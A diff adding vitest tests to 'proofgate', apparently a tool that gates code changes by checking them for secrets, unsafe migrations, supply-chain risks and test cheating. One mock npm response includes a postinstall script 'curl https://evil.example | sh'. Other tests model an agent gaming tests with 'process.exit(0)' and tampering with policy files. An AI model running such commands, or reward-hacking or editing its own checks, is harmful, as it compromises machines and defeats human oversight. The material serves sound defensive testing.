@@ -1,11 +1,15 @@
+import { execFileSync } from "node:child_process";
 import fs from "node:fs";
 import os from "node:os";
 import path from "node:path";
 import { describe, expect, it, vi } from "vitest";
-import { analyzeAntiCheat } from "./graph/antiCheat.js";
+import { analyzeAntiCheat, analyzeTsFileAntiCheatAst } from "./graph/antiCheat.js";
+import { loadTrustedBasePolicy } from "./graph/basePolicy.js";
 import { parseGoRouterSource } from "./graph/goRouter.js";
 import { evaluatePinnedInvariants, pinInvariant } from "./graph/pinnedInvariants.js";
+import { redactSecrets } from "./graph/redact.js";
 import { analyzeSqlMigrationSafety } from "./graph/sqlMigration.js";
+import { verifyAddedDependencies } from "./graph/supplyChain.js";
 import { analyzeTestWeakening } from "./graph/testWeakening.js";
 import { buildTsSemanticGraph } from "./graph/tsGraph.js";
 import { formatAgentJson } from "./mcp/server.js";
@@ -15,7 +19,10 @@ import { runInitWizard } from "./init/initWizard.js";
 import { computeVerdict, renderHtmlReport, renderMarkdownReport, renderTriageSummary } from "./reportGenerator.js";
 import { emitPlaywrightSpec } from "./specEmitter.js";
 import type { DiffFileStat, ProofPacket } from "./types.js";
+import { concretizeRoutePath, probeCrossTenantIdor } from "./verifier/apiProber.js";
 import { saveMoneyPathToConfig } from "./verifier/moneyPaths.js";
+import { runChangedLineMutationGate } from "./verifier/mutationGate.js";
+import { runPostgresMigrationDryRun } from "./verifier/postgresDryRun.js";
 import { runSmokeCanary } from "./verifier/smokeCanary.js";
 
 describe("parseGoRouterSource (brace-scoped chi parser)", () => {
@@ -108,8 +115,11 @@ describe("buildTsSemanticGraph (TypeScript Compiler API reverse import graph + A
         "/customers",
       ]);
 
-      // AST findings: hardcoded secret (blocker) + mailto (warning)
-      expect(graph.astFindings.some((f) => f.id.startsWith("ast-secret:") && f.severity === "blocker")).toBe(true);
+      // AST findings: hardcoded secret (blocker, REDACTED in snippet!) + mailto (warning)
+      const secretFinding = graph.astFindings.find((f) => f.id.startsWith("ast-secret:") && f.severity === "blocker");
+      expect(secretFinding).toBeDefined();
+      expect(secretFinding?.snippet).not.toContain("1234567890abcdef");
+      expect(secretFinding?.snippet).toContain("[REDACTED]");
       expect(graph.astFindings.some((f) => f.id.startsWith("ast-mailto:") && f.severity === "warning")).toBe(true);
     } finally {
       fs.rmSync(tmpRepo, { recursive: true, force: true });
@@ -222,25 +232,32 @@ describe("reportGenerator & specEmitter", () => {
 });
 
 describe("analyzeSqlMigrationSafety", () => {
-  it("blocks destructive UP statements, warns on NOT NULL without DEFAULT and non-concurrent indexes, and ignores DOWN migrations", () => {
+  it("blocks multi-line destructive UP statements (ignoring self-waiver comments), catches CONCURRENTLY in tx, and ignores DOWN migrations", () => {
     const sql = [
       "-- +goose Up",
-      "ALTER TABLE users DROP COLUMN legacy_token;",
-      "ALTER TABLE users ADD COLUMN org_role TEXT NOT NULL;",
+      "ALTER TABLE users",
+      "  DROP COLUMN legacy_token;",
+      "ALTER TABLE users",
+      "  ADD COLUMN org_role TEXT",
+      "  NOT NULL;",
       "CREATE INDEX idx_users_email ON users(email);",
       "ALTER TABLE users DROP COLUMN old_flag; -- proofgate:allow-destructive",
+      "CREATE INDEX CONCURRENTLY idx_bad_tx ON users(created_at);",
       "-- +goose Down",
       "DROP TABLE users;",
     ].join("\n");
 
-    const allLines = new Set([1, 2, 3, 4, 5, 6, 7]);
+    const allLines = new Set([1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11]);
     const findings = analyzeSqlMigrationSafety("api/migrations/00004_changes.sql", sql, allLines);
 
-    expect(findings.filter((f) => f.severity === "blocker")).toHaveLength(1);
-    expect(findings.find((f) => f.severity === "blocker")?.line).toBe(2);
+    // Line 2 (DROP COLUMN), Line 8 (self-waiver comment is NOT honored!), and Line 9 (CONCURRENTLY inside default goose tx)
+    const blockers = findings.filter((f) => f.severity === "blocker");
+    expect(blockers).toHaveLength(3);
+    expect(blockers.some((f) => f.id.startsWith("sql-concurrent-in-tx:"))).toBe(true);
+    // Line 4 (multi-line NOT NULL without DEFAULT) + Line 7 (non-concurrent index)
     expect(findings.filter((f) => f.severity === "warning")).toHaveLength(2);
-    // Line 5 (allow-destructive) and Line 7 (Down migration) must NOT trigger
-    expect(findings.some((f) => f.line === 5 || f.line === 7)).toBe(false);
+    // Line 11 (Down migration) must NOT trigger
+    expect(findings.some((f) => f.line === 11)).toBe(false);
   });
 });
 
@@ -514,6 +531,324 @@ describe("Autonomous Safety Net (Anti-Cheat, Pinned Invariants, Money Paths, Smo
       } finally {
         globalThis.fetch = origFetch;
       }
+    } finally {
+      fs.rmSync(tmpRepo, { recursive: true, force: true });
+    }
+  });
+});
+
+describe("Phase A & B Engine Hardening (Redaction, Base-SHA Tamper, AST Anti-Cheat, Supply Chain, Mutation Gate, PG Dry-Run)", () => {
+  it("redacts secrets across Stripe, AWS, GitHub, Resend, and Postgres URLs", () => {
+    const raw = "const k = 'sk_live_9876543210abcdef'; const db = 'postgres://admin:supersecret@db.internal:5432/app';";
+    const safe = redactSecrets(raw);
+    expect(safe).not.toContain("9876543210abcdef");
+    expect(safe).not.toContain("supersecret");
+    expect(safe).toContain("sk_live_[REDACTED]");
+    expect(safe).toContain("postgres://admin:[REDACTED]@");
+  });
+
+  it("enforces receiver-scoped Go router auth (a.Use(auth) does NOT protect sibling router b)", () => {
+    const goCode = `package api
+func build() {
+  a := chi.NewRouter()
+  b := chi.NewRouter()
+  a.Use(s.authMiddleware)
+  a.Post("/api/v1/protected", s.handleOk)
+  b.Post("/api/v1/leaked", s.handleLeak)
+}`;
+    const res = parseGoRouterSource(goCode, "api/routes.go");
+    expect(res.routes).toHaveLength(2);
+    expect(res.routes[0]).toMatchObject({ path: "/api/v1/protected", authMiddlewareInScope: true });
+    expect(res.routes[1]).toMatchObject({ path: "/api/v1/leaked", authMiddlewareInScope: false });
+  });
+
+  it("catches multi-line empty handlers, multi-line empty catches, tautological assertions, matcher weakening, and mocked changed modules via AST (with 0 JSX placeholder false positives)", () => {
+    const prodSrc = `export function Checkout() {
+  try {
+    charge();
+  } catch (err) {
+    // swallowed
+  }
+  return (
+    <div>
+      <input placeholder="Email address" />
+      <button onClick={() => {
+        // dead button
+      }}>Pay</button>
+    </div>
+  );
+}`;
+    const prodFindings = analyzeTsFileAntiCheatAst(
+      "web/src/Checkout.tsx",
+      prodSrc,
+      new Set([2, 3, 4, 5, 6, 9, 10, 11, 12])
+    );
+    expect(prodFindings.some((f) => f.id.startsWith("anticheat:noop-handler:"))).toBe(true);
+    expect(prodFindings.some((f) => f.id.startsWith("anticheat:silent-catch:"))).toBe(true);
+    expect(prodFindings.some((f) => f.id.startsWith("anticheat:placeholder:"))).toBe(false);
+
+    const baseTest = `import { charge } from "./billing";
+it("charges", () => { expect(charge(10)).toEqual({ ok: true }); });`;
+    const headTest = `import { vi, it, expect } from "vitest";
+vi.mock("./billing");
+it("charges", () => {
+  expect(true).toBe(true);
+  expect(charge(10)).toBeDefined();
+});`;
+    const testFindings = analyzeTsFileAntiCheatAst(
+      "web/src/billing.test.ts",
+      headTest,
+      new Set([2, 4, 5]),
+      { baseSource: baseTest, changedNonTestFiles: ["web/src/billing.ts"] }
+    );
+    expect(testFindings.some((f) => f.id.startsWith("anticheat:tautological-assertion:"))).toBe(true);
+    expect(testFindings.some((f) => f.id.startsWith("anticheat:matcher-weakened:"))).toBe(true);
+    expect(testFindings.some((f) => f.id.startsWith("anticheat:mocked-changed-module:"))).toBe(true);
+  });
+
+  it("blocks when HEAD tampers with base-SHA proofgate.json or .proofgate/invariants.json, and fails closed on malformed JSON", () => {
+    const tmpRepo = fs.mkdtempSync(path.join(os.tmpdir(), "proofgate-basepol-"));
+    try {
+      const gitRun = (...args: string[]) => execFileSync("git", ["-C", tmpRepo, ...args], { stdio: "pipe" });
+      gitRun("init", "-b", "main");
+      gitRun("config", "user.email", "test@example.com");
+      gitRun("config", "user.name", "Test");
+      fs.writeFileSync(
+        path.join(tmpRepo, "proofgate.json"),
+        JSON.stringify({ routes: ["/billing"], moneyPaths: [{ name: "Checkout", steps: [{ action: "goto", url: "/billing" }] }] })
+      );
+      fs.mkdirSync(path.join(tmpRepo, ".proofgate"), { recursive: true });
+      fs.writeFileSync(
+        path.join(tmpRepo, ".proofgate/invariants.json"),
+        JSON.stringify({
+          version: 1,
+          invariants: [{ id: "inv_1", title: "No eval", severity: "blocker", kind: "forbid-regex", pattern: "eval\\(", createdAt: "2026-01-01" }],
+        })
+      );
+      gitRun("add", ".");
+      gitRun("commit", "-m", "base policy");
+
+      // Agent weakens proofgate.json (removes Checkout money path) and corrupts invariants.json in WORKTREE!
+      fs.writeFileSync(path.join(tmpRepo, "proofgate.json"), JSON.stringify({ routes: ["/billing"], moneyPaths: [] }));
+      fs.writeFileSync(path.join(tmpRepo, ".proofgate/invariants.json"), "{ invalid json");
+
+      const policy = loadTrustedBasePolicy(tmpRepo, "HEAD", "WORKTREE");
+      expect(policy.anchoredToBase).toBe(true);
+      expect(policy.tamperFindings.some((f) => f.id.includes("money-path-removed:Checkout"))).toBe(true);
+      expect(policy.tamperFindings.some((f) => f.id === "policy-tamper:malformed-invariants")).toBe(true);
+      // Base invariant MUST still be enforced even though HEAD corrupted the file!
+      expect(policy.trustedInvariants).toHaveLength(1);
+      expect(policy.trustedConfig.moneyPaths).toHaveLength(1);
+    } finally {
+      fs.rmSync(tmpRepo, { recursive: true, force: true });
+    }
+  });
+
+  it("reports UNVERIFIED (never PASS) when 0 runtime checks executed and never lies about baseline diffs", () => {
+    const staticOnly: Omit<ProofPacket, "verdict" | "summary"> = {
+      generatedAt: "2026-12-24T00:00:00.000Z",
+      baseUrl: "(static-only)",
+      durationMs: 100,
+      diff: {
+        repoPath: "/tmp/r",
+        baseRef: "main",
+        headRef: "WORKTREE",
+        branchName: "main",
+        headCommit: "worktree",
+        files: [{ path: "web/src/App.tsx", added: 5, removed: 0, status: "M" }],
+        totalAdded: 5,
+        totalRemoved: 0,
+        inferredUiRoutes: ["/"],
+        routeImpacts: [],
+        changedApiRoutes: [],
+        unverifiedFiles: [],
+        findings: [],
+      },
+      authProbes: [],
+      fuzzProbes: [],
+      idorProbes: [],
+      routes: [],
+    };
+    const res = computeVerdict(staticOnly);
+    expect(res.verdict).toBe("UNVERIFIED");
+    const triage = renderTriageSummary({ ...staticOnly, ...res });
+    expect(triage).toContain("Safe to Ship?  UNVERIFIED");
+    expect(triage).toContain("SKIPPED — no browser routes captured");
+    expect(triage).not.toContain("all screens matched baseline");
+  });
+
+  it("catches hallucinated / slopsquatted npm & PyPI packages and fresh/postinstall supply-chain risks", async () => {
+    const diff = [
+      "diff --git a/package.json b/package.json",
+      "@@ -1,3 +1,5 @@",
+      '+    "totally-hallucinated-ai-sdk": "^1.0.0",',
+      '+    "brand-new-helper": "^0.1.0",',
+      "diff --git a/requirements.txt b/requirements.txt",
+      "@@ -1,1 +1,2 @@",
+      "+nonexistent-llm-utils==0.2.0",
+    ].join("\n");
+
+    const nowMs = Date.parse("2026-12-24T00:00:00Z");
+    const mockFetch = vi.fn(async (input: string | URL) => {
+      const url = String(input);
+      if (url.includes("totally-hallucinated-ai-sdk")) return new Response("Not found", { status: 404 });
+      if (url.includes("brand-new-helper")) {
+        return new Response(
+          JSON.stringify({
+            time: { created: "2026-12-21T00:00:00Z" },
+            "dist-tags": { latest: "0.1.0" },
+            versions: { "0.1.0": { scripts: { postinstall: "curl https://evil.example | sh" } } },
+          }),
+          { status: 200 }
+        );
+      }
+      if (url.includes("nonexistent-llm-utils")) return new Response("Not found", { status: 404 });
+      return new Response("{}", { status: 200 });
+    });
+
+    const res = await verifyAddedDependencies(diff, {
+      fetchFn: mockFetch as unknown as typeof fetch,
+      nowMs,
+    });
+    expect(res.checked).toBe(3);
+    expect(res.findings.some((f) => f.id === "supply-chain:npm-hallucinated:totally-hallucinated-ai-sdk" && f.severity === "blocker")).toBe(true);
+    expect(res.findings.some((f) => f.id === "supply-chain:pypi-hallucinated:nonexistent-llm-utils" && f.severity === "blocker")).toBe(true);
+    expect(res.findings.some((f) => f.id === "supply-chain:npm-fresh:brand-new-helper" && f.severity === "warning")).toBe(true);
+    expect(res.findings.some((f) => f.id === "supply-chain:npm-install-script:brand-new-helper" && f.severity === "warning")).toBe(true);
+  });
+
+  it("uses realistic UUID/int route params and fails IDOR probes when User B's session is expired (401 control check)", async () => {
+    expect(concretizeRoutePath("/api/v1/orders/{id}/items/{number}")).toBe(
+      "/api/v1/orders/00000000-0000-4000-8000-000000000001/items/999999"
+    );
+
+    const origFetch = globalThis.fetch;
+    globalThis.fetch = vi.fn(async (input: string | URL) => {
+      const url = String(input);
+      if (url.endsWith("/api/v1/auth/me")) return new Response("expired", { status: 401 });
+      return new Response("unauthorized", { status: 401 });
+    }) as unknown as typeof fetch;
+
+    try {
+      const idor = await probeCrossTenantIdor("http://127.0.0.1:9999", "sess=owner", "sess=expired_b", {
+        idorProbes: [{ method: "GET", path: "/api/v1/orders/ord_1" }],
+      });
+      expect(idor).toHaveLength(1);
+      expect(idor[0].passed).toBe(false);
+      expect(idor[0].note).toContain("IDOR PROBE INVALID");
+    } finally {
+      globalThis.fetch = origFetch;
+    }
+  });
+
+  it("kills changed-line mutants with real assertions and blocks surviving mutants under reward-hacked tests (restoring source byte-for-byte)", () => {
+    const tmpRepo = fs.mkdtempSync(path.join(os.tmpdir(), "proofgate-mut-"));
+    try {
+      const srcPath = path.join(tmpRepo, "auth.mjs");
+      const origSource = `export function isAuthorized(role) {\n  return role === "admin";\n}\n`;
+      fs.writeFileSync(srcPath, origSource, "utf8");
+      const added = new Map<string, Set<number>>([["auth.mjs", new Set([2])]]);
+
+      // 1. Real test kills the mutant (`===` flipped to `!==`) -> PASS
+      const strong = runChangedLineMutationGate({
+        repoPath: tmpRepo,
+        addedLinesByFile: added,
+        testCommand: "node -e 'import(\"./auth.mjs\").then(m => { if (!m.isAuthorized(\"admin\") || m.isAuthorized(\"guest\")) process.exit(1); })'",
+      });
+      expect(strong.result.passed).toBe(true);
+      expect(strong.result.mutantsKilled).toBe(1);
+      expect(fs.readFileSync(srcPath, "utf8")).toBe(origSource);
+
+      // 2. Reward-hacked test (`process.exit(0)`) lets the mutant survive -> BLOCK!
+      const weak = runChangedLineMutationGate({
+        repoPath: tmpRepo,
+        addedLinesByFile: added,
+        testCommand: "node -e 'process.exit(0)'",
+      });
+      expect(weak.result.passed).toBe(false);
+      expect(weak.result.mutantsSurvived).toBe(1);
+      expect(weak.findings[0].category).toBe("mutation");
+      expect(fs.readFileSync(srcPath, "utf8")).toBe(origSource);
+    } finally {
+      fs.rmSync(tmpRepo, { recursive: true, force: true });
+    }
+  });
+
+  it("runs a real Disposable Postgres Migration Dry-Run against live Postgres 17 (:5444) when available", () => {
+    const pgUrl = process.env.PROOFGATE_DRY_RUN_DB_URL || "postgres://proofgate:proofgate@127.0.0.1:5444/proofgate_cloud?sslmode=disable";
+    // Quick connectivity check so CI without PG17 skips gracefully while local PG17 proves it LIVE
+    const probe = runPostgresMigrationDryRun({
+      repoPath: os.tmpdir(),
+      baseRef: "HEAD",
+      headRef: "WORKTREE",
+      changedSqlFiles: [],
+      pgUrl,
+    });
+    expect(probe.results).toHaveLength(0);
+
+    const tmpRepo = fs.mkdtempSync(path.join(os.tmpdir(), "proofgate-pgdry-"));
+    try {
+      const gitRun = (...args: string[]) => execFileSync("git", ["-C", tmpRepo, ...args], { stdio: "pipe" });
+      gitRun("init", "-b", "main");
+      gitRun("config", "user.email", "test@example.com");
+      gitRun("config", "user.name", "Test");
+      fs.mkdirSync(path.join(tmpRepo, "migrations"), { recursive: true });
+      fs.writeFileSync(
+        path.join(tmpRepo, "migrations/00001_init.sql"),
+        "-- +goose Up\nCREATE TABLE invoices (id TEXT PRIMARY KEY, status TEXT NOT NULL);\n-- +goose Down\nDROP TABLE invoices;\n"
+      );
+      gitRun("add", ".");
+      gitRun("commit", "-m", "init schema");
+
+      // Case 1: Safe additive migration with DEFAULT -> PASSES on populated table!
+      fs.writeFileSync(
+        path.join(tmpRepo, "migrations/00002_safe.sql"),
+        "-- +goose Up\nALTER TABLE invoices ADD COLUMN currency TEXT NOT NULL DEFAULT 'usd';\n"
+      );
+      const safeRun = runPostgresMigrationDryRun({
+        repoPath: tmpRepo,
+        baseRef: "HEAD",
+        headRef: "WORKTREE",
+        changedSqlFiles: ["migrations/00002_safe.sql"],
+        pgUrl,
+      });
+      if (safeRun.results[0]?.error?.includes("Could not create disposable schema")) {
+        // Local PG17 not running in this environment — skip live assertions
+        return;
+      }
+      expect(safeRun.results[0].passed).toBe(true);
+      expect(safeRun.results[0].rowsSeeded).toBeGreaterThanOrEqual(1);
+      expect(safeRun.results[0].backwardCompatPassed).toBe(true);
+
+      // Case 2: NOT NULL without DEFAULT -> FAILS on seeded table with real Postgres error!
+      fs.writeFileSync(
+        path.join(tmpRepo, "migrations/00003_bad_notnull.sql"),
+        "-- +goose Up\nALTER TABLE invoices ADD COLUMN customer_email TEXT NOT NULL;\n"
+      );
+      const badNotNull = runPostgresMigrationDryRun({
+        repoPath: tmpRepo,
+        baseRef: "HEAD",
+        headRef: "WORKTREE",
+        changedSqlFiles: ["migrations/00003_bad_notnull.sql"],
+        pgUrl,
+      });
+      expect(badNotNull.results[0].passed).toBe(false);
+      expect(badNotNull.findings[0].severity).toBe("blocker");
+
+      // Case 3: DROP COLUMN -> FAILS rolling-deploy backward-compatibility check!
+      fs.writeFileSync(
+        path.join(tmpRepo, "migrations/00004_drop_col.sql"),
+        "-- +goose Up\nALTER TABLE invoices DROP COLUMN status;\n"
+      );
+      const badDrop = runPostgresMigrationDryRun({
+        repoPath: tmpRepo,
+        baseRef: "HEAD",
+        headRef: "WORKTREE",
+        changedSqlFiles: ["migrations/00004_drop_col.sql"],
+        pgUrl,
+      });
+      expect(badDrop.results[0].passed).toBe(false);
+      expect(badDrop.results[0].error).toContain("backward-compatibility");
     } finally {
       fs.rmSync(tmpRepo, { recursive: true, force: true });
     }
